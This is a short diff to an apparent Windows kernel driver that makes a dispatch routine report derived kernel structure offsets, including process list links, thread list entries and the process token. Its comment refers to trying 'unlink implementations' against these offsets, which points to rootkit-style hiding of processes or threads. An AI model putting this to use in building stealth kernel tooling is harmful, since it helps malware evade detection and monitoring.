@@ -1566,8 +1566,28 @@ NTSTATUS yghv_proc_dispatch(const void *in, ULONG in_len,
         o[5] = stats[4];                    /* probe best good   */
         o[6] = stats[5];                    /* probe best closed */
         o[7] = ((stats[7] & 0xFFFFULL) << 16) | (stats[6] & 0xFFFFULL);
+        /*
+         * 9.608e -- THE DERIVED OFFSETS THEMSELVES.
+         *
+         * Every previous round reported MASK BITS ("did the derivation succeed")
+         * and never the value it produced. Three unlink implementations were
+         * then tried against an offset nobody had ever read: the mask said TLIST
+         * was derived, and that was the entire evidence.
+         *
+         * A joint-search probe can converge on a self-consistent PAIR that is
+         * not the right pair. Reading the number is the only way to tell, and
+         * for ETHREAD.ThreadListEntry the published value on 19041 x64 is
+         * around 0x4F0 -- a probe that reports 0x640 is reporting something
+         * else.
+         */
+        o[8]  = (UINT64)g_yghv_off.unique_process_id;
+        o[9]  = (UINT64)g_yghv_off.active_process_links;
+        o[10] = (UINT64)g_yghv_off.thread_list_head;
+        o[11] = (UINT64)g_yghv_off.thread_list_entry;
+        o[12] = (UINT64)g_yghv_off.thread_process;
+        o[13] = (UINT64)g_yghv_off.token;
         st = STATUS_SUCCESS;
-        *info = 8 * 8;
+        *info = 14 * 8;
         break;
     }
 
